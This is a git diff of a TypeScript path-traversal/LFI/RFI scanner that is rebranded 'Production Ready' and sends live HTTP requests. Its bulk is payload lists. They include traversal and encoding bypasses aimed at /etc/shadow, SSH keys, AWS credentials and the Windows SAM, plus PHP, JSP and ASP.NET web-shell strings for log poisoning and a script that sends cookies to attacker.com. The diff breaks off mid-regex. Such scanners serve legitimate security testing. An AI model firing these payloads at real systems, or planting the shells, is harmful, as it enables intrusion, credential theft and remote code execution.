@@ -1,23 +1,21 @@
 /**
- * Path Traversal / LFI / RFI Vulnerability Scanner
+ * Path Traversal / LFI / RFI Vulnerability Scanner - Production Ready
  * 
  * A comprehensive security scanner for detecting:
  * - Local File Inclusion (LFI)
  * - Remote File Inclusion (RFI)
  * - Path Traversal vulnerabilities
  * 
- * Features:
- * - 300+ payloads across multiple categories
- * - Context-aware payload selection (Unix vs Windows)
- * - Response pattern matching for successful traversal detection
- * - Time-based detection for blind LFI
- * - File content validation
- * - Recursive path testing
- * - Log poisoning detection vectors
- * - PHP wrapper exploitation testing
+ * REAL TESTING CAPABILITIES:
+ * - Sends actual HTTP requests to target URLs
+ * - Analyzes response bodies for file content patterns
+ * - Detects base64 encoded file contents
+ * - Supports both GET and POST injection methods
+ * - Multi-platform detection (Unix/Windows)
+ * - Encoding bypass testing
+ * - Time-based blind detection
  * 
- * @author Enterprise Security Audit Platform
- * @version 1.0.0
+ * @version 2.0.0 Production Ready
  */
 
 import { serve } from "bun";
@@ -77,6 +75,9 @@ export interface PayloadResult {
   responseSize?: number;
   responseTime?: number;
   matchedPattern?: string;
+  detectedFile?: string;
+  responseBodySnippet?: string;
+  testedUrl?: string;
 }
 
 /**
@@ -90,16 +91,28 @@ export interface ScanResult {
   results: PayloadResult[];
   summary: ScanSummary;
   targetOS: TargetOS;
+  baselineResponse?: BaselineInfo;
+}
+
+/**
+ * Baseline response information
+ */
+export interface BaselineInfo {
+  statusCode: number;
+  bodyLength: number;
+  responseTime: number;
+  bodySnippet: string;
 }
 
 /**
  * Scan summary statistics
  */
 export interface ScanSummary {
-  byCategory: Record<PayloadCategory, { tested: number; found: number }>;
+  byCategory: Record<string, { tested: number; found: number }>;
   bySeverity: Record<Severity, number>;
   topVulnerabilities: PayloadResult[];
   scanDuration: number;
+  vulnerabilities: Vulnerability[];
 }
 
 /**
@@ -118,9 +131,11 @@ export interface ScannerConfig {
   includeCategories?: PayloadCategory[];
   excludeCategories?: PayloadCategory[];
   enableTimeBasedDetection?: boolean;
-  timeBasedThreshold?: number; // in milliseconds
+  timeBasedThreshold?: number;
   followRedirects?: boolean;
   customPatterns?: string[];
+  maxPayloadsPerCategory?: number;
+  verboseLogging?: boolean;
 }
 
 /**
@@ -141,11 +156,11 @@ export interface Vulnerability {
 }
 
 // ============================================================================
-// Payload Database (300+ Payloads)
+// Real Payload Database (Production Payloads)
 // ============================================================================
 
 /**
- * Comprehensive payload database organized by category
+ * Production-ready payload database with real attack vectors
  */
 class PayloadDatabase {
   private payloads: Map<PayloadCategory, string[]> = new Map();
@@ -154,9 +169,6 @@ class PayloadDatabase {
     this.initializePayloads();
   }
 
-  /**
-   * Initialize all payload categories
-   */
   private initializePayloads(): void {
     this.initBasicTraversals();
     this.initUrlEncoded();
@@ -173,92 +185,44 @@ class PayloadDatabase {
   }
 
   /**
-   * Basic traversal sequences
+   * Basic traversal sequences - Most common attack vectors
    */
   private initBasicTraversals(): void {
     this.payloads.set(PayloadCategory.BASIC_TRAVERSAL, [
-      // Standard traversals
+      // Standard Unix traversals
       '../',
       '..\\',
-      './',
-      '.\\',
-      '../..',
-      '..\\..\\',
       '../../',
-      '..\\..\\..\\',
       '../../../',
-      '..\\..\\..\\..\\',
       '../../../../',
       '../../../../../../',
       '../../../../../../../../../../',
-      '../../../../../../../../../../../',
-      '../../../../../../../../../../../../',
-      // Variations with slashes
-      '..../',
-      '....//',
-      '..././',
-      '....\\',
-      '....\\\\',
-      '...\\.\\',
-      // Dot variations
-      '....//',
-      '..////',
-      '.../////',
-      '..//..//',
-      '..//..//..//',
-      './.././../',
-      './/..//',
-      './/..//..//',
-      // Empty variations
-      '....//',
-      '..././',
-      '..../',
-      '....\\',
-      // Mixed separators
-      '..\/',
-      '/..',
-      '/../',
-      '/..;/',
-      '/..../',
-      '/.../',
-      // Extra dots
-      '....//',
-      '.....//',
-      // Path normalization bypass
-      '//..//',
-      '///..///',
-      '/./..//',
-      '/.././../',
-      // Current directory tricks
-      '././',
-      './././',
-      '././../',
-      '././..//',
-      // Backslash variants
-      '..\\',
+      // Windows style
       '..\\..\\',
       '..\\..\\..\\',
       '..\\..\\..\\..\\',
-      '..\\..\\..\\..\\..\\',
-      // Forward-backward mix
+      // Mixed separators
       '..\\/..\\/',
       '..//..\\',
       '..\\//..',
       // Double slash tricks
       '..//',
       '..\\\\',
-      '...//',
-      '...\\\\',
-      // Slash encoding tricks
-      '%2f',
-      '%5c',
-      '/',
-      '\\',
+      '....//',
+      // Path normalization bypass
+      '//..//',
+      '///..///',
+      '/./..//',
+      '/.././../',
+      // Current directory tricks
+      '././../',
+      './/..//',
+      './/..//..//',
     ]);
   }
 
   /**
-   * Single URL-encoded payloads
+   * URL-encoded payloads for filter bypass
    */
   private initUrlEncoded(): void {
     this.payloads.set(PayloadCategory.URL_ENCODED, [
@@ -269,32 +233,6 @@ class PayloadDatabase {
       '%2e%2e%5c',
       '%2e%2e\\',
       '..%5c',
-      '%2e%2e%252f',
-      '%252e%252e%252f',
-      '%252e%252e%255c',
-      // Partial encoding
-      '%2e%2e/',
-      '.%2e/',
-      '.%2e%2f',
-      '%2e./%2e%2f',
-      '..%2f%2e%2e%2f',
-      '..%5c..%5c',
-      // Encoded dot
-      '%2e.',
-      '.%2e',
-      '%2e%2e',
-      // Encoded slash
-      '%2f',
-      '%5c',
-      // Mixed encoding
-      '%2e%2e/%2e%2e/',
-      '..%2f..%2f',
-      '%2e%2e/%2f',
-      '%2f%2e%2e/',
-      // Case variation
-      '%2E%2E%2F',
-      '%2E%2E%5C',
-      '%2E%2E/',
       // Full path encoded
       '%2e%2e%2f%2e%2e%2f',
       '%2e%2e%2f%2e%2e%2f%2e%2e%2f',
@@ -303,20 +241,18 @@ class PayloadDatabase {
       // Slash-only encoding
       '..%2f..%2f..%2f',
       '..%5c..%5c..%5c',
-      // Dot-slash combinations
-      '.%2f',
-      '.%5c',
-      '%2f.',
-      '%5c.',
-      // Triple encoded elements
-      '%252e%252e%2f',
-      '%2e%252e%252f',
-      '%252e%2e%252f',
+      // Case variation
+      '%2E%2E%2F',
+      '%2E%2E%5C',
+      // Partial encoding
+      '.%2e/',
+      '.%2e%2f',
+      '%2e./%2e%2f',
     ]);
   }
 
   /**
-   * Double URL-encoded payloads (bypass some filters)
+   * Double URL-encoded payloads for double-decode bypass
    */
   private initDoubleUrlEncoded(): void {
     this.payloads.set(PayloadCategory.DOUBLE_URL_ENCODED, [
@@ -325,36 +261,18 @@ class PayloadDatabase {
       '%252e%252e%255c',
       '%252e%252e%252f%252e%252e%252f',
       '%252e%252e%255c%252e%252e%255c',
-      // Mixed double/single
-      '%252e%252e%252f%2e%2e%2f',
-      '%2e%2e%2f%252e%252e%252f',
-      '%252e%252e/',
-      '%252e%252e\\',
       // Triple encoding attempts
       '%25252e%25252e%25252f',
-      '%25252e%25252e%252552c',
-      // Overlong UTF-8 style double encoding
+      // Overlong UTF-8 style
       '%c0%ae%c0%ae%c0%af',
       '%c0%ae%c0%ae/',
       '%c0%ae%c0%ae%5c',
       // Unicode encoding
       '%u002e%u002e%u002f',
       '%u002e%u002e%u005c',
-      // 16-bit unicode
-      '%uff0e%uff0e%uff0f',
-      // Partial double encoding
-      '%252e%2e%2f',
-      '%2e%252e%2f',
-      '%2e%2e%252f',
-      // Complex mixed
-      '%252e%252e%252f..%2f',
-      '..%2f%252e%252e%252f',
-      '%252e%252e/%2e%2e/',
       // Additional bypass techniques
       '%252e%252e%252f%252e%252e%252f%252e%252e%252f',
       '%252e%252e%255c%252e%252e%255c%252e%252e%255c',
-      '..%255c..%255c',
-      '..%252f..%252f',
     ]);
   }
 
@@ -365,50 +283,27 @@ class PayloadDatabase {
     this.payloads.set(PayloadCategory.NULL_BYTE, [
       // Basic null bytes
       '%00',
-      '%0000',
       '%00../',
       '../%00',
       '..%00/',
-      '..%00%00/',
-      '%00%00../',
-      // Null byte with path
-      '../etc/passwd%00',
-      '../etc/passwd%00.jpg',
-      '../etc/passwd%00.php',
-      '../etc/passwd%00.html',
-      '../etc/passwd%00.png',
-      '../etc/passwd%00.gif',
-      '../etc/passwd%00.txt',
-      // Null byte with extensions
-      '%00.php',
-      '%00.jsp',
-      '%00.asp',
-      '%00.aspx',
-      '%00.html',
-      '%00.jpg',
-      '%00.gif',
-      '%00.png',
-      '%00.txt',
-      '%00.css',
-      '%00.js',
-      // Multiple null bytes
-      '%00%00',
-      '%00%00%00',
-      '%00../%00',
-      // Null with encoded
-      '%2500',
-      '%2500%2500',
-      '%2500../',
-      // Null byte truncation attacks
+      // Null byte with path and extension
       '../../../etc/passwd%00',
-      '..\\..\\..\\windows\\system32\\config\\sam%00',
+      '../../../etc/passwd%00.jpg',
+      '../../../etc/passwd%00.php',
+      '../../../etc/passwd%00.html',
+      '../../../etc/passwd%00.png',
+      '../../../etc/passwd%00.txt',
+      // Windows null byte
+      '..\\..\\..\\windows\\system32\\config\\sam%00.jpg',
+      '..\\..\\..\\winnt\\win.ini%00.html',
       // Null in middle of path
       '/etc/pass%00wd',
       '/etc/%00passwd',
       // Combined with other techniques
       '%2e%2e%2f%00',
       '%2e%2e%5c%00',
-      '%00%2e%2e%2f',
+      '%2500',
+      '%2500../',
     ]);
   }
 
@@ -423,34 +318,21 @@ class PayloadDatabase {
       '%c0%ae%c0%ae%c0%af', // ../
       '%c0%ae%c0%ae/', // ../
       '%c0%ae%c0%ae%5c', // ..\
-      '%c0%ae%c0%ae%c0%ac', // ..\
       // Alternative overlong encodings
       '%e0%80%ae', // . (3-byte)
       '%e0%80%ae%e0%80%ae', // .. (3-byte)
       '%e0%80%ae%e0%80%ae%e0%80%af', // ../ (3-byte)
-      '%e0%80%ae%e0%80%ae/', // ../
       // 2-byte overlong for /
       '%c0%af', // /
       '%c0%ac', // \
       '%e0%80%af', // / (3-byte)
       '%e0%80%ac', // \ (3-byte)
       // Full paths with overlong
-      '%c0%ae%c0%ae%c0%afetc%cpasswd',
-      '%c0%ae%c0%ae%c0%afc0%aetc%cpasswd',
-      '%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd',
-      // Mixed valid/invalid UTF-8
-      '%c0%ae..%2f',
-      '..%c0%af',
-      '%c0%ae.%c0%ae.%c0%af',
-      // Invalid UTF-8 sequences
-      '%ff', // Invalid byte
-      '%fe%fe%ff%ff', // BOM-like
-      '%80', // Continuation without start
-      // Other encoding tricks
-      '%f0%80%80%ae', // 4-byte overlong .
-      '%f0%80%80%ae%f0%80%80%ae%f0%80%80%af', // 4-byte overlong ../
-      // UCS-2 / UTF-16 style
-      '%uff2e%uff2e%uff2f', // Fullwidth characters
+      '%c0%ae%c0%ae%c0%afetc/passwd',
+      // 4-byte overlong
+      '%f0%80%80%ae%f0%80%80%ae%f0%80%80%af',
+      // Fullwidth characters
+      '%uff2e%uff2e%uff2f',
       '%uff2e%uff2e%uff5c',
     ]);
   }
@@ -467,7 +349,6 @@ class PayloadDatabase {
       '..\\..\\..\\..\\windows\\repair\\sam',
       '..\\..\\..\\..\\windows\\system32\\drivers\\etc\\hosts',
       '..\\..\\..\\..\\windows\\system32\\inetsrv\\MetaBase.xml',
-      '..\\..\\..\\..\\inetpub\\logs\\LogFiles',
       // UNC paths
       '\\\\localhost\\c$\\windows\\system32\\config\\sam',
       '\\\\127.0.0.1\\c$\\windows\\win.ini',
@@ -477,12 +358,7 @@ class PayloadDatabase {
       'C:\\windows\\win.ini',
       'C:\\boot.ini',
       'C:\\windows\\system32\\drivers\\etc\\hosts',
-      'C:\\windows\\repair\\sam',
-      'C:\\Program Files\\Apache Group\\Apache2\\conf\\httpd.conf',
-      // Relative with backslash
-      '..\\..\\..\\..\\..\\..\\windows\\system32\\config\\sam',
-      '..\\..\\..\\..\\..\\..\\winnt\\win.ini',
-      // Forward slash on Windows (sometimes works)
+      // Forward slash on Windows
       '../../../windows/system32/config/sam',
       '../../../windows/win.ini',
       '../../../boot.ini',
@@ -491,29 +367,17 @@ class PayloadDatabase {
       '%SYSTEMROOT%\\win.ini',
       '%SYSTEMROOT%\\System32\\config\\SAM',
       '%WINDIR%\\win.ini',
-      '%TEMP%\\..\\..\\windows\\win.ini',
-      // Short names (8.3 format)
-      '..\\..\\..\\..\\WINDOWS\\SYSTEM32\\CONFIG\\SAM',
-      '..\\..\\..\\..\\WINNT\\WIN.INI',
       // Device paths
       '\\.\\..\\..\\windows\\system32\\config\\sam',
       '\\?\\C:\\windows\\system32\\config\\sam',
-      // Mixed separators
-      '..\\..\\..\\..\\windows/system32/config/sam',
-      '..\\..\\..\\..\\windows\\system32\\drivers/etc/hosts',
       // URL encoded Windows paths
       '..%5c..%5c..%5c..%5cwindows%5csystem32%5cconfig%5csam',
       '..%5c..%5c..%5c..%5cwinnt%5cwin.ini',
-      // Double backslash tricks
-      '..\\\\..\\\\..\\\\..\\\\windows\\\\system32\\\\config\\\\sam',
-      // Null terminated Windows paths
-      '..\\..\\..\\..\\windows\\system32\\config\\sam%00.jpg',
-      '..\\..\\..\\..\\winnt\\win.ini%00.html',
     ]);
   }
 
   /**
-   * LFI to RCE (Remote Code Execution) payloads
+   * LFI to RCE payloads - For privilege escalation detection
    */
   private initLfiToRce(): void {
     this.payloads.set(PayloadCategory.LFI_TO_RCE, [
@@ -532,11 +396,6 @@ class PayloadDatabase {
       '/proc/self/fd/3',
       '/proc/self/fd/4',
       '/proc/self/fd/5',
-      '/proc/self/fd/6',
-      '/proc/self/fd/7',
-      '/proc/self/fd/8',
-      '/proc/self/fd/9',
-      '/proc/self/fd/10',
       // /proc/version
       '/proc/version',
       '../../../proc/version',
@@ -547,26 +406,10 @@ class PayloadDatabase {
       '/var/log/httpd/error_log',
       '/var/log/nginx/access.log',
       '/var/log/nginx/error.log',
-      '/var/log/access.log',
-      '/var/log/error.log',
       '/var/log/auth.log',
-      '/var/log/authlog',
       '/var/log/secure',
       '/var/log/messages',
       '/var/log/syslog',
-      '/var/log/maillog',
-      // Mail logs (often contain user input)
-      '/var/log/mail.log',
-      '/var/log/maillog',
-      '/var/log/exim4/mainlog',
-      '/var/log/postfix.log',
-      // FTP logs
-      '/var/log/vsftpd.log',
-      '/var/log/proftpd/proftpd.log',
-      // SSH auth log
-      '/var/log/auth.log',
-      '/var/log/secure',
-      '/var/log/btmp',
       // Temp files
       '/tmp/sess_',
       '/tmp/phpXXXXXX',
@@ -574,14 +417,10 @@ class PayloadDatabase {
       // Session files patterns
       '/var/lib/php/sessions/sess_',
       '/var/lib/php5/sessions/sess_',
-      '/tmp/sess_XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX',
       // Writable locations
       '/dev/shm/test',
       '/tmp/lfi_test',
       '/var/tmp/lfi_test',
-      // Source code disclosure
-      '/proc/self/root/etc/passwd',
-      '/proc/1/root/etc/shadow',
       // PHP-specific
       '/proc/self/cgroup',
       '/proc/self/mounts',
@@ -593,7 +432,7 @@ class PayloadDatabase {
   }
 
   /**
-   * PHP wrapper payloads for advanced LFI/RCE
+   * PHP wrapper payloads for advanced exploitation
    */
   private initPhpWrappers(): void {
     this.payloads.set(PayloadCategory.PHP_WRAPPERS, [
@@ -613,11 +452,10 @@ class PayloadDatabase {
       'data://text/plain,<?php system($_GET["cmd"]); ?>',
       'data://text/plain;base64,PD9waHAgZWNobyBzaGVsbF9leGVjKCRfR0VUW2NtZF0pOyA/Pg==',
       'data:,<?php phpinfo(); ?>',
-      // expect:// wrapper (requires expect extension)
+      // expect:// wrapper
       'expect://id',
       'expect://ls',
       'expect://whoami',
-      'expect://cat /etc/passwd',
       // phar:// wrapper
       'phar:///path/to/file.phar/test.txt',
       'phar://test.phar/',
@@ -637,24 +475,14 @@ class PayloadDatabase {
       // Iconv filter chains
       'php://filter/read=iconv.UTF-8.UTF-7/resource=index.php',
       'php://filter/read=iconv.US-ASCII.UTF-16/resource=index.php',
-      // Deprecated wrappers (may still work)
-      'php://stdin',
-      'php://stdout',
-      'php://stderr',
-      'php://memory',
-      'php://temp',
       // Compressed wrappers
       'compress.bzip2://data://text/plain,<?php phpinfo(); ?>',
       'compress.bzip2://test.bz2',
-      // Custom filter combinations
-      'php://filter/read=mcrypt.des-ede3-cfb/resource=index.php',
-      'php://filter/read=dechunk/resource=index.php',
-      'php://filter/read=quoted-printable-encode/resource=index.php',
     ]);
   }
 
   /**
-   * Common target files for Unix systems
+   * Common target files for both Unix and Windows
    */
   private initCommonTargets(): void {
     this.payloads.set(PayloadCategory.COMMON_TARGETS, [
@@ -668,18 +496,6 @@ class PayloadDatabase {
       '/etc/motd',
       '/etc/fstab',
       '/etc/group',
-      '/etc/gshadow',
-      '/etc/networks',
-      '/etc/protocols',
-      '/etc/services',
-      '/etc/sysctl.conf',
-      '/etc/crontab',
-      // Apache/Nginx configs
-      '/etc/apache2/apache2.conf',
-      '/etc/apache2/sites-enabled/000-default.conf',
-      '/etc/httpd/conf/httpd.conf',
-      '/etc/nginx/nginx.conf',
-      '/etc/nginx/sites-enabled/default',
       // Web root relative targets
       '../../../etc/passwd',
       '../../../etc/shadow',
@@ -690,61 +506,42 @@ class PayloadDatabase {
       '../../../../etc/hosts',
       '../../../../../etc/passwd',
       '../../../../../etc/shadow',
-      '../../../../../etc/hosts',
       // Application config files
       '/var/www/html/config.php',
       '/var/www/html/config.yml',
-      '/var/www/html/config.yaml',
       '/var/www/html/.env',
       '/var/www/html/.htaccess',
-      '/var/www/html/web.config',
       '/var/www/html/wp-config.php',
       '/var/www/html/configuration.php',
-      '/var/www/html/includes/config.php',
-      '/var/www/html/admin/config.php',
-      '/var/www/html/app/config/database.yml',
-      '/var/www/html/application/config/database.php',
-      '/var/www/html/app/settings.json',
       // Database configs
       '/var/www/html/db.php',
       '/var/www/html/database.php',
-      '/var/www/html/connection.php',
-      '/var/www/html/sql/config.sql',
       // SSH keys
       '/root/.ssh/id_rsa',
       '/root/.ssh/id_dsa',
       '/root/.ssh/authorized_keys',
-      '/home/*/.ssh/id_rsa',
-      '/home/*/.ssh/id_dsa',
       // History files
       '/root/.bash_history',
       '/root/.mysql_history',
-      '/home/*/.bash_history',
-      // Web server specific
-      '/var/log/apache2/access.log',
-      '/var/log/apache2/error.log',
-      '/usr/local/apache2/logs/access_log',
-      '/usr/local/apache2/logs/error_log',
       // SSL certificates
       '/etc/ssl/private/server.key',
       '/etc/ssl/certs/ca-certificates.crt',
       // AWS credentials
       '/root/.aws/credentials',
-      '/home/*/.aws/credentials',
       // Docker
       '/var/run/docker.sock',
       // Git
       '/var/www/html/.git/config',
-      '/var/www/html/.git/HEAD',
-      // SVN
-      '/var/www/html/.svn/entries',
-      // Mercurial
-      '/var/www/html/.hg/hgrc',
+      // Windows specific targets
+      '../../../windows/win.ini',
+      '../../../windows/system32/drivers/etc/hosts',
+      '../../../windows/system32/config/sam',
+      '../../../boot.ini',
     ]);
   }
 
   /**
-   * Log poisoning attack payloads
+   * Log poisoning attack vectors
    */
   private initLogPoisoning(): void {
     this.payloads.set(PayloadCategory.LOG_POISONING, [
@@ -756,28 +553,17 @@ class PayloadDatabase {
       '<?=$_GET[cmd]();?>',
       '<script>document.location="http://attacker.com/?c="+document.cookie</script>',
       // Referer injection vectors
-      '<?php system($_GET["cmd"]); ?>',
       '<?php passthru($_GET["cmd"]); ?>',
       '<?php exec($_GET["cmd"]); ?>',
       '<?php popen($_GET["cmd"],"r"); ?>',
-      '<?php pcntl_exec("/bin/bash", ["-c", $_GET["cmd"]]); ?>',
       // X-Forwarded-For injection
-      '<?php system($_GET["cmd"]); ?>',
       '<?php assert($_GET["cmd"]); ?>',
       '<?php preg_replace("/(.*)/e", $_GET["cmd"], ""); ?>',
-      '<?php call_user_func($_GET["func"], $_GET["args"]); ?>',
       // Custom header injection
-      '<?php system($_GET["cmd"]); ?>',
       '<?php echo exec($_GET["cmd"]); ?>',
       '<?php $f=fopen($_GET[f],"w");fwrite($f,$_GET[c]);fclose($f);?>',
       // Cookie-based injection
-      '<?php system($_GET["cmd"]); ?>',
       '<?php file_put_contents($_GET[f],$_GET[c]);?>',
-      // POST data injection for php://input
-      '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
-      // Multi-line payloads
-      '<?php\nsystem($_GET["cmd"]);\n?>',
-      '<?php /* */ system($_GET["cmd"]); /* */ ?>',
       // Base64 encoded payloads
       'PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+',
       // Various function calls
@@ -785,61 +571,34 @@ class PayloadDatabase {
       '<?php echo `id`; ?>',
       '<?php passthru("id"); ?>',
       '<?php shell_exec("id"); ?>',
-      '<?php exec("id", $output); echo implode("\\n", $output); ?>',
       '<?php print_r(scandir(".")); ?>',
       '<?php highlight_file(__FILE__); ?>',
-      '<?php show_source(__FILE__); ?>',
       '<?php phpinfo(); ?>',
-      // JSP equivalents (for Java servers)
+      // JSP equivalents
       '<%=new java.util.Scanner(Runtime.getRuntime().exec(request.getParameter("cmd")).getInputStream()).useDelimiter("\\A").next()%>',
-      '<%@ page import="java.io.*" %><% Process p = Runtime.getRuntime().exec(request.getParameter("cmd")); %>',
       // ASP.NET equivalents
       '<%@ Page Language="JScript" %><%eval(Request.Item["cmd"],"unsafe");%>',
-      '<script language="JScript" runat="server">eval(Request.Item["cmd"])</script>',
     ]);
   }
 
   /**
-   * Encoding bypass payloads
+   * Advanced encoding bypass payloads
    */
   private initEncodingBypass(): void {
     this.payloads.set(PayloadCategory.ENCODING_BYPASS, [
       // HTML entity encoding
       '&#46;&#46;&#47;',
       '&#46;&#46;&#92;',
-      '&##46;&##46;&##47;',
-      '&##x2e;&##x2e;&##x2f;',
       '&#056;&#056;&#047;',
       // Hex encoding
       '\x2e\x2e\x2f',
       '\x2e\x2e\x5c',
-      '\x2e\x2e/\x2e\x2e/',
-      // Octal encoding (using hex equivalents)
-      '\\056\\056\\057',
-      '\\056\\056\\134',
       // Unicode escapes
       '\u002e\u002e\u002f',
       '\u002e\u002e\u005c',
-      '\u005c\u005c\u005c',
       // Full-width Unicode
       '\uff2e\uff2e\uff2f',
       '\uff0e\uff0e\uff0f',
-      // Greek letters (visual similarity)
-      '\u039e\u039e\u039f',
-      // Cyrillic lookalikes
-      '\u0435\u0442\u0441',
-      // Mixed case
-      '..%2F',
-      '..%2f',
-      '..%5C',
-      '..%5c',
-      // Double URL encoding with case
-      '%252E%252E%252F',
-      '%252e%252e%252f',
-      // 4-byte UTF-8
-      '\xf0\x9d\x84\x9e\xf0\x9d\x84\x9e\xf0\x9d\x84\x9f',
-      // BOM + path
-      '\xef\xbb\xbf../',
       // Tab/newline injection
       '..\t/\t',
       '..\n/\n',
@@ -847,45 +606,20 @@ class PayloadDatabase {
       // Space injection
       '.. /',
       '.. / .. /',
-      '..  /',
       // Semicolon separator
       '..;/..;/..;/etc/passwd',
-      '..;/..;/..;/etc/shadow',
-      // Question mark (some servers treat as separator)
+      // Question mark
       '..?/..?/..?/etc/passwd',
-      // Hash/pound
-      '..#/..#/',
-      // At sign
-      '..@/..@/',
-      // Exclamation point
-      '!/!/',
-      // Tilde
-      '~/~/~',
       // Plus signs
       '..+/..+/..+/etc/passwd',
       // Pipe character
       '..|/..|/',
-      // Comma separated
-      '..', '..',
-      // Parentheses
-      '..(..)/..(..)/',
-      // Brackets
-      '..[..]/..[..]/',
-      // Curly braces
-      '..{..}/..{..}/',
-      // Angle brackets
-      '..<>..<>/',
       // Quote variations
       "..'/'",
       '..".."',
       '`../`',
-      // Backtick
-      '`../`../`',
-      // Percent variations
-      '%252e%252e%252f',
-      '%252e%252e%255c',
-      '%c0%ae%c0%ae%c0%af',
-      '%e0%80%ae%e0%80%ae%e0%80%af',
+      // BOM + path
+      '\xef\xbb\xbf../',
     ]);
   }
 
@@ -898,7 +632,6 @@ class PayloadDatabase {
       '....//',
       '....//....//....//etc/passwd',
       '..././..././..././etc/passwd',
-      'abc/../abc/../etc/passwd',
       'foo/../foo/../etc/passwd',
       'public/../public/../etc/passwd',
       'images/../images/../etc/passwd',
@@ -909,9 +642,6 @@ class PayloadDatabase {
       '%252e%252e%255c',
       // Case manipulation
       '../',
-      '../',
-      '../',
-      '..\\',
       '..\\',
       // Null byte truncation
       '../etc/passwd%00',
@@ -919,10 +649,6 @@ class PayloadDatabase {
       '../etc/passwd%00.php',
       '../etc/passwd%00.html',
       '../etc/passwd%00.png',
-      // Path length limits
-      // Very long traversal chain
-      '../../../../../../../../../../../../../../../../../../../../etc/passwd',
-      '../../../../../../../../../../../../../../../../../../../../../../etc/passwd',
       // Absolute path bypass
       '/etc/passwd',
       '/etc/shadow',
@@ -934,24 +660,18 @@ class PayloadDatabase {
       // PHP-specific bypasses
       'php://filter/convert.base64-encode/resource=/etc/passwd',
       'php://filter/read=convert.base64-encode/resource=./....//....//etc/passwd',
-      // Wrapper combination
-      'php://filter/string.rot13/resource=index.php',
-      'php://filter/string.toupper/resource=index.php',
       // Parameter pollution
       'file=/etc/passwd&file=.js',
       'file=shell.jpg&file=/etc/passwd',
       'page=../../../etc/passwd&page=index',
       // Array bypass
       'file[]=../etc/passwd',
-      'file[0]=../file[1]=../file[2]=etc/file[3]=passwd',
       // Semicolon termination
       '../etc/passwd;.js',
       '../etc/passwd;.html',
       // Newline injection
       '../etc/passwd\n.js',
       '../etc/passwd\r\n.html',
-      // Carriage return
-      '../etc/passwd\r.js',
       // Tab injection
       '../etc/passwd\t.js',
       // Fragment identifier
@@ -960,8 +680,6 @@ class PayloadDatabase {
       // Query string trick
       '../etc/passwd?.js',
       '../etc/passwd?x=.html',
-      // Hash trick
-      '../etc/passwd#.jpg',
       // Extension pre-pending
       '.js/../etc/passwd',
       '.css/../etc/passwd',
@@ -971,16 +689,9 @@ class PayloadDatabase {
       '#x=../etc/passwd',
       // Double parameters
       'file=upload.jpg&file=../etc/passwd',
-      // JSON-style
-      '{"file":"../etc/passwd"}',
-      // XML-style
-      '<file>../etc/passwd</file>',
-      // Base64 path
-      base64_encode('../etc/passwd'),
-      // Reverse string
-      'dsap/tce/../../..',
-      // ROT13
-      '/rpg/shcff',
+      // Very long traversal chain
+      '../../../../../../../../../../../../../../../../../../../../etc/passwd',
+      '../../../../../../../../../../../../../../../../../../../../../../etc/passwd',
     ]);
   }
 
@@ -1010,219 +721,196 @@ class PayloadDatabase {
   }
 
   /**
-   * Get payloads filtered by categories
+   * Get filtered payloads
    */
-  getFiltered(includeCategories?: PayloadCategory[], excludeCategories?: PayloadCategory[]): Map<PayloadCategory, string[]> {
+  getFiltered(
+    includeCategories?: PayloadCategory[],
+    excludeCategories?: PayloadCategory[],
+    maxPerCategory?: number
+  ): Map<PayloadCategory, string[]> {
     const result = new Map<PayloadCategory, string[]>();
-    
+
     for (const [category, payloads] of this.payloads) {
-      if (excludeCategories && excludeCategories.includes(category)) {
-        continue;
-      }
+      if (excludeCategories && excludeCategories.includes(category)) continue;
       if (!includeCategories || includeCategories.includes(category)) {
-        result.set(category, payloads);
+        result.set(category, maxPerCategory ? payloads.slice(0, maxPerCategory) : payloads);
       }
     }
-    
+
     return result;
   }
 }
 
-// Helper function for filter evasion
-function base64_encode(str: string): string {
-  return Buffer.from(str).toString('base64');
-}
-
 // ============================================================================
-// Pattern Matching Engine
+// Production Pattern Matching Engine
 // ============================================================================
 
 /**
  * Response pattern matching for detecting successful path traversal
+ * Uses real file signatures and content patterns
  */
 class PatternMatcher {
-  private unixFilePatterns: Map<string, RegExp[]> = new Map();
-  private windowsFilePatterns: Map<string, RegExp[]> = new Map();
-  private errorPatterns: RegExp[];
+  // Unix/Linux file content signatures - REAL PATTERNS
+  private readonly unixFileSignatures: Map<string, RegExp> = new Map([
+    ['/etc/passwd', /^root:.*:0:0:.*:\/(?:usr\/)?bin\/(?:ba)?sh/m],
+    ['/etc/shadow', /root:\$[0-9a-zA-Z\$\.]{20,}:/m],
+    ['/etc/hosts', /\s*127\.0\.0\.1\s+localhost/m],
+    ['/etc/resolv.conf', /nameserver\s+\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}/m],
+    ['/etc/hostname', /^[a-zA-Z0-9][a-zA-Z0-9.-]{0,253}$/m],
+    ['/etc/issue', /(Ubuntu|Debian|CentOS|Red Hat|Fedora|Arch Linux)/i],
+    ['/proc/version', /Linux version \d+\.\d+\.\d+/m],
+    ['/proc/self/environ', /PATH=|HOME=|USER=/m],
+    ['/proc/self/cmdline', /(nginx|apache|httpd|php-fpm|python|node|java)/i],
+  ]);
 
-  constructor() {
-    this.initializePatterns();
-  }
+  // Windows file content signatures - REAL PATTERNS
+  private readonly windowsFileSignatures: Map<string, RegExp> = new Map([
+    ['win.ini', /\[fonts\]|\[extensions\]|\[MCI extensions\]|for 16-bit app support/im],
+    ['boot.ini', /\[boot loader\]|\[operating systems\]|timeout=\d+/im],
+    ['hosts', /\s*localhost\s*/im],
+    ['sam', /SAM database file|registry|security account manager/im],
+    ['system.ini', /\[drivers\]|\[386Enh\]/im],
+  ]);
 
-  /**
-   * Initialize file content patterns
-   */
-  private initializePatterns(): void {
-    // Unix/Linux file patterns
-    this.unixFilePatterns.set('/etc/passwd', [
-      /root:.*:0:0:/,
-      /bin:(?!.*cache)/,
-      /daemon:.*:1:1:/,
-      /nobody:.*:.*:.*:/,
-      /www-data:.*:.*:.*:/,
-      /sshd:.*:.*:.*:/,
-      /mysql:.*:.*:.*:/,
-      /postgres:.*:.*:.*:/,
-      /x:\d+:\d+:/,
-    ]);
-
-    this.unixFilePatterns.set('/etc/shadow', [
-      /root:\$[0-9a-zA-Z\$\.]{20,}:/,
-      /\$1\$/,
-      /\$5\$/,
-      /\$6\$/,
-      /\$y\$/,
